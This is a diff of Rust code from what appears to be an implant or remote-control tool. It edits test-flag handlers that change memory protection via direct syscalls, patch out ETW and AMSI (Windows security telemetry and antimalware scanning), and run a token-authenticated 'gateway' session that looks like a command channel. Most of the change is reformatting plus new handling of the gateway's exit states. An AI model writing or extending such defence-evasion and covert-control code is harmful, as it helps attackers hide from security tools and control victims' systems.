@@ -41,8 +41,14 @@ pub fn cli_args(args: Vec<String>) {
         let addr = buf.as_mut_ptr();
         println!("old={:?}", unsafe { os::syscalls::protect(addr, 64, 0x04) });
         unsafe { std::ptr::write_volatile(addr, 0x90) };
-        println!("restored={:?}", unsafe { os::syscalls::protect(addr, 64, 0x20) });
-        println!("etw={} amsi={}", os::evasion::patch_etw(), os::evasion::patch_amsi());
+        println!("restored={:?}", unsafe {
+            os::syscalls::protect(addr, 64, 0x20)
+        });
+        println!(
+            "etw={} amsi={}",
+            os::evasion::patch_etw(),
+            os::evasion::patch_amsi()
+        );
         std::process::exit(0);
     }
     if has("--gwtest") {
@@ -52,9 +58,22 @@ pub fn cli_args(args: Vec<String>) {
                 println!("msg {} {}", m.id, m.content);
             }
         });
-        let mut sess = net::gateway::Session { seq: 0, sid: String::new(), own: String::new() };
-        let r = net::gateway::run(&os::config::token(), &mut sess, &tx, &|| false);
-        println!("gateway returned ok={}", r.is_ok());
+        let mut sess = net::gateway::Session {
+            seq: 0,
+            sid: String::new(),
+            own: String::new(),
+        };
+        let mut cursor = String::new();
+        let end = net::gateway::run(&os::config::token(), &mut sess, &tx, &|| false, &mut cursor);
+        let tag = match end {
+            net::gateway::End::Quiesce => "quiesce",
+            net::gateway::End::Retry => "retry",
+            net::gateway::End::Fatal(c) => {
+                println!("fatal close {c}");
+                "fatal"
+            }
+        };
+        println!("gateway returned {tag} cursor={cursor}");
         std::process::exit(0);
     }
     if let Some(i) = args.iter().position(|a| a == "--hmac") {
